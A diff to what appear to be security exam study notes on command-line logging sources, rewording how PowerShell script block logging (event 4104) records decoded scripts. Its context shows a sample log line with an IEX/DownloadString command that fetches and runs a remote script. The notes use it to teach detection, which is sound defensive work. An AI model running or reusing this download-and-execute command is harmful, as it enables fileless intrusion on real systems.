@@ -60,7 +60,7 @@ Command-line activity is logged in several places:
 | Source | What it records |
 | --- | --- |
 | Windows event 4688 (with command-line auditing) | Every new process with its parent and command line |
-| PowerShell Operational log, event 4104 (script block logging) | The content of PowerShell code as it runs, after decoding |
+| PowerShell Operational log, event 4104 (script block logging) | The content of every script block PowerShell processes: the code it actually runs, after decoding |
 | Sysmon (Sysinternals) event 1 | Process creation with command line, hashes and parent |
 | Linux shell history (`~/.bash_history`) | Commands typed in interactive shells; easy for an attacker to clear |
 | Linux `auditd` | System calls and executions according to audit rules |
@@ -69,7 +69,7 @@ Command-line activity is logged in several places:
 4104  ScriptBlockText: IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.23/a.ps1')
 ```
 
-Download-and-execute in memory (`IEX` runs the downloaded string): a fileless technique that only script block logging or a network log will show. An `-EncodedCommand` (`-enc`) argument in 4688 holds Base64 of UTF-16LE text; event 4104 shows the decoded script.
+Download-and-execute in memory (`IEX` runs the downloaded string): a fileless technique that only script block logging or a network log will show. An `-EncodedCommand` (`-enc`) argument in 4688 holds Base64 of UTF-16LE text; event 4104 records the script block that PowerShell processed, so the script appears there as readable code.
 
 > **Exam trap.** An HTTP 200 response to an attack request does not prove that the attack worked, and a 404 proves it did not reach a resource; read the size and what follows. And an empty `.bash_history` on a server with interactive users is itself suspicious.
 
